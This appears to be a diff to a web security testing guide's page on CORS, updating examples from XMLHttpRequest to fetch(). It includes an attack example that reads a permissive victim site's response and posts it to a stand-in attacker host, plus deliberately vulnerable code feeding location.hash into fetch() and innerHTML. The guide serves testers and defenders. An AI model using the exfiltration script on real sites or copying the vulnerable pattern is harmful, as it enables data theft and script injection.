@@ -6,7 +6,7 @@
 
 ## Summary
 
-[Cross Origin Resource Sharing](https://en.wikipedia.org/wiki/Cross-origin_resource_sharing) (CORS) is a mechanism that enables a web browser to perform cross-domain requests using the XMLHttpRequest (XHR) Level 2 (L2) API in a controlled manner. In the past, the XHR L1 API only allowed requests to be sent within the same origin as it was restricted by the [Same Origin Policy](https://developer.mozilla.org/en-US/docs/Web/Security/Defenses/Same-origin_policy) (SOP).
+[Cross Origin Resource Sharing](https://en.wikipedia.org/wiki/Cross-origin_resource_sharing) (CORS) is a mechanism that enables a web browser to perform cross-domain requests using APIs such as `fetch()` and `XMLHttpRequest` (XHR) in a controlled manner. In the past, XHR only allowed requests to be sent within the same origin as it was restricted by the [Same Origin Policy](https://developer.mozilla.org/en-US/docs/Web/Security/Defenses/Same-origin_policy) (SOP).
 
 Cross-origin requests have an [`Origin`](https://fetch.spec.whatwg.org/#origin-header) header that identifies the origin initiating the request (scheme, host, and port, such as `https://example.com:8443`, or `null`) and is always sent to the server. CORS defines the protocol to use between a web browser and a server to determine whether a cross-origin request is allowed. HTTP [headers](https://en.wikipedia.org/wiki/Cross-origin_resource_sharing#Headers) are used to accomplish this.
 
@@ -39,7 +39,7 @@ Access-Control-Allow-Credentials: true
 
 ### Input Validation
 
-XHR L2 introduces the possibility of creating a cross-domain request using the XHR API for backwards compatibility. This can introduce security vulnerabilities that in XHR L1 were not present. Interesting points of the code to exploit would be URLs that are passed to XMLHttpRequest without validation, specially if absolute URLs are allowed because that could lead to code injection. Likewise, other part of the application that can be exploited is if the response data is not escaped and we can control it by providing user-supplied input.
+CORS allows cross-domain requests to be made with the `fetch()` and XHR APIs, which can introduce security vulnerabilities that did not exist when requests were limited to the same origin. Interesting points of the code to exploit would be URLs that are passed to `fetch()` or `XMLHttpRequest` without validation, specially if absolute URLs are allowed because that could lead to code injection. Likewise, other part of the application that can be exploited is if the response data is not escaped and we can control it by providing user-supplied input.
 
 ### Other Headers
 
@@ -74,25 +74,20 @@ Content-Type: application/xml
 [Response Body]
 ```
 
-If a response contains sensitive data, an attacker can steal it through the usage of XHR:
+If a response contains sensitive data, an attacker can steal it through the usage of `fetch()`:
 
 ```html
 <html>
     <head></head>
     <body>
         <script>
-            var xhr = new XMLHttpRequest();
-            xhr.onreadystatechange = function() {
-                if (this.readyState == 4 && this.status == 200) {
-                    var xhr2 = new XMLHttpRequest();
+            // victim.site: vulnerable server with `Access-Control-Allow-Origin: *` header
+            fetch("https://victim.site")
+                .then(function (response) { return response.text(); })
+                .then(function (text) {
                     // attacker.server: attacker listener to steal response
-                    xhr2.open("POST", "https://attacker.server", true);
-                    xhr2.send(xhr.responseText);
-                }
-            };
-            // victim.site: vulnerable server with `Access-Control-Allow-Origin: *` header 
-            xhr.open("GET", "https://victim.site", true);
-            xhr.send();
+                    fetch("https://attacker.server", { method: "POST", body: text, mode: "no-cors" });
+                });
         </script>
     </body>
 </html>
@@ -181,17 +176,14 @@ Vulnerable code:
 
 ```html
 <script>
-    var req = new XMLHttpRequest();
-
-    req.onreadystatechange = function() {
-        if(req.readyState==4 && req.status==200) {
-            document.getElementById("div1").innerHTML=req.responseText;
-        }
-    }
-
     var resource = location.hash.substring(1);
-    req.open("GET",resource,true);
-    req.send();
+    fetch(resource)
+        .then(function (response) {
+            return response.ok ? response.text() : Promise.reject(response.status);
+        })
+        .then(function (text) {
+            document.getElementById("div1").innerHTML = text;
+        });
 </script>
 
 <body>
